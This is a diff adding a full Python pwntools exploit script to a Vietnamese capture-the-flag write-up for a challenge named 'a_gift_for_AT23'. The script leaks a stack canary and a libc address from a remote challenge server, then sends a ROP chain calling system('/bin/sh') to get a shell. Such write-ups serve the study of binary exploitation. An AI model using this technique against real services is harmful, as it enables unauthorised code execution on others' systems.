@@ -177,5 +177,47 @@ Thời điểm gọi system:
 
 <img width="917" height="260" alt="image" src="https://github.com/user-attachments/assets/8b3ac314-78b6-426a-98ee-d24b8f6708e9" />
 
-
 Thành công tạo shell trên server.
+
+# Full Script:
+```py
+#!/usr/bin/env python3
+from pwn import *
+exe = ELF("./a_gift_for_AT23_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-2.44.so",checksec=False)
+context.binary = exe
+
+#p=process(exe.path)
+p=remote('62.171.183.36',30011)
+
+p.sendafter(b'>',b'A'*0x19)     
+p.recvuntil(b'A'*0x19)
+canary=u64(b'\x00'+p.recv(7))
+log.info('canary: '+hex(canary))
+
+payload=b'A'*0x18
+payload+=p64(canary)
+payload+=b'A'*8
+payload+=b'\xa2'
+p.sendafter(b'>',payload)
+
+p.sendafter(b'>',b'A'*0x40)
+p.recvuntil(b'A'*0x40)
+libc_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=libc_leak-0x2a641
+log.info('libc leak '+hex(libc_leak))
+
+pop_rdi=libc.address+0x000000000003d61d
+
+payload=b'A'*0x18
+payload+=p64(canary)
+payload+=b'A'*8
+payload+=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload+=p64(libc.sym['system'])
+p.sendafter(b'>',payload)
+
+p.interactive()
+```
+
+<h1 align="center">a_gift_for_AT23</h1>
